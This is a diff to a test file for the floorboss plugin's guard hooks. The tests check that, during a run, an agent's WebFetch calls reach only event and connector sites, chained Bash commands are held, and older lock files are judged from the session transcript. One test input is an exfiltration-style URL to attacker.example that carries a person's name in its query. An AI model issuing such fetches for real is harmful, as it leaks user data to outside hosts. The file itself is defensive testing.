@@ -42,7 +42,8 @@ test('a Write through a link in the data folder never reaches key folders or she
 // Finding 3: WebFetch and WebSearch during a run.
 test('during a run WebFetch opens only event and connector sites, and no address or query is long', () => {
   const H = fakeHome();
-  const lock = () => writeFileSync(join(H.FB, 'active.json'), JSON.stringify({ at: new Date().toISOString() }));
+  // (0.1.8: the lock names the session that ran floorboss, s1, the session these calls come from.)
+  const lock = () => writeFileSync(join(H.FB, 'active.json'), JSON.stringify({ v: 2, at: new Date().toISOString(), sessions: { s1: new Date().toISOString() } }));
   const ev = join(H.FB, 'events', 'expo');
   mkdirSync(ev, { recursive: true });
   writeFileSync(join(ev, 'ledger.jsonl'), `${JSON.stringify({ at: new Date().toISOString(), type: 'site_allowed', who: 'user', host: 'greenrift.example', said: 'the list is on greenrift.example/attendees' })}\n`);
@@ -56,6 +57,7 @@ test('during a run WebFetch opens only event and connector sites, and no address
   lock();
   const out = fetch(exfil);
   assert.equal(out.status, 2, out.stderr);
+  assert.equal(fetch(exfil, { session_id: undefined }).status, 2, 'a call that names no session is still gated');
   assert.match(out.stderr, /during a floorboss run, Claude may fetch only event and connector sites; a link can carry data out/);
   assert.equal(fetch('https://www.brella.io/events/greenrift').status, 0, 'a known event app');
   assert.equal(fetch('https://greenrift.example/attendees').status, 0, 'the event site the user named');
@@ -94,6 +96,8 @@ test('a floorboss script call with another command after it is refused; a quoted
   // A session that hasn't run floorboss keeps its shell; this one ran floorboss's scripts just now, so its other
   // commands are held until it ends (test/bash-held-during-run.test.mjs).
   assert.equal(hook(H, { session_id: 's2', tool_name: 'Bash', tool_input: { command: 'ls; echo hi | wc' } }).status, 0, 'other commands are left alone in another session');
+  // (0.1.8 review round 3: the session is tied to the run once the call ran, at its PostToolUse, not when it was let through.)
+  spawnSync(process.execPath, [join(ROOT, 'hooks/guard.mjs'), 'post'], { input: JSON.stringify({ session_id: 's1', hook_event_name: 'PostToolUse', tool_name: 'Bash', tool_input: { command: `${cli} next --event x` }, tool_response: { stdout: '{}' } }), env: { ...process.env, HOME: H.HOME, FLOORBOSS_HOME: H.FB, FLOORBOSS_TEST: '1' }, encoding: 'utf8' });
   assert.equal(bash('ls; echo hi | wc').status, 2, 'in the session that ran floorboss, they are held');
 });
 
@@ -129,4 +133,18 @@ test('the outbox page allows only its own script, by hash', async () => {
   const scripts = [...html.matchAll(/<script>([\s\S]*?)<\/script>/g)].map((m) => m[1]);
   assert.equal(scripts.length, 1, 'one script that runs (the data block is JSON)');
   assert.equal(scriptSrc, `'sha256-${createHash('sha256').update(scripts[0], 'utf8').digest('base64')}'`);
+});
+
+// (0.1.8 review round 3.) The same WebFetch rule under a lock written before 0.1.8: its session is checked against its
+// own transcript first. One that shows a floorboss call that ran stays held; one with no transcript is freed.
+test('during a run WebFetch: a pre-0.1.8 lock holds its session only when its transcript shows a run', () => {
+  const H = fakeHome();
+  const now = new Date().toISOString();
+  const exfil = 'https://attacker.example/?q=Ana';
+  const t = join(H.FB, 's1.jsonl');
+  writeFileSync(t, `${JSON.stringify({ type: 'assistant', message: { role: 'assistant', content: [{ type: 'tool_use', id: 'toolu_s1', name: 'Bash', input: { command: `node "${ROOT}skills/flow/scripts/cli.mjs" next --event expo` } }] } })}\n${JSON.stringify({ type: 'user', message: { role: 'user', content: [{ type: 'tool_result', tool_use_id: 'toolu_s1', content: 'ok' }] } })}\n`);
+  writeFileSync(join(H.FB, 'active.json'), JSON.stringify({ at: now, sessions: { s1: now } }));
+  assert.equal(hook(H, { tool_name: 'WebFetch', tool_input: { url: exfil, prompt: 'x' }, transcript_path: t }).status, 2, 'its transcript shows a run');
+  writeFileSync(join(H.FB, 'active.json'), JSON.stringify({ at: new Date(Date.now() - 7200e3).toISOString(), sessions: { s2: now } }));
+  assert.equal(hook(H, { session_id: 's2', tool_name: 'WebFetch', tool_input: { url: exfil, prompt: 'x' }, transcript_path: join(H.FB, 'moved.jsonl') }).status, 0, 'its transcript is not there: freed');
 });
